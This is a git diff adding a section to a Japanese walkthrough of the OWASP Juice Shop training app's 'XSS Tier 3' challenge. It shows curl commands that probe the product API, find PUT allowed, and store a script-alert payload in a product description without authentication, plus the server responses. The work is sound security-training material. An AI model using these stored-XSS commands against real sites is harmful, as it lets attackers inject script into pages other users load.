@@ -279,3 +279,62 @@ Burp Suite側で下記のようにリクエストが確認できる
 ```
 適当なユーザでログインし、/administrationにアクセスするとXSS2のアラートが確認できる  
 達成
+
+### 18.XSS Tier 3
+フロントエンドに機能を一切使用せずにXSSを実行せよとのこと
+
+商品検索時のリクエストをデベロッパーツール->ネットワークタブで確認すると、  
+```
+/api/Products/
+```
+へ投げていることがわかる  
+
+上記API宛にcurlでリクエストを送信してみる  
+ターミナルを立ち上げ、下記をリクエスト  
+```
+curl -X OPTIONS -D - 'http://[juice shop path]/api/Products/1'
+```
+
+レスポンス
+```
+HTTP/1.1 204 No Content
+Server: Cowboy
+Connection: keep-alive
+X-Powered-By: Express
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET,HEAD,PUT,PATCH,POST,DELETE
+Vary: Access-Control-Request-Headers
+Content-Length: 0
+Date: Tue, 10 Dec 2019 15:52:26 GMT
+Via: 1.1 vegur
+```
+
+PUTメソッドが使えることがわかったので下記を投げてみる  
+```
+curl -X PUT "https://[juice shop path]/api/Products/1" -H "Content-Type: application/json" --data-binary '{"description":"<script>alert(\"XSS3\")</script>"}'
+```
+
+レスポンス
+```
+{
+	"status": "success",
+	"data": {
+		"id": 1,
+		"name": "Apple Juice (1000ml)",
+		"description": "<script>alert(\"XSS3\")</script>",
+		"price": 1.99,
+		"image": "apple_juice.jpg",
+		"createdAt": "2019-12-10T14:26:42.000Z",
+		"updatedAt": "2019-12-10T15:53:51.000Z",
+		"deletedAt": null
+	}
+}
+```
+
+成功レスポンスが返却され、サイトにアクセスするとXSSが実行されている  
+達成
+
+アラートが出続けてしまうので、下記でOFFにできる
+```
+curl -X PUT "https://[juice shop path]/api/Products/1" -H "Content-Type: application/json" --data-binary '{"description":""}'
+```
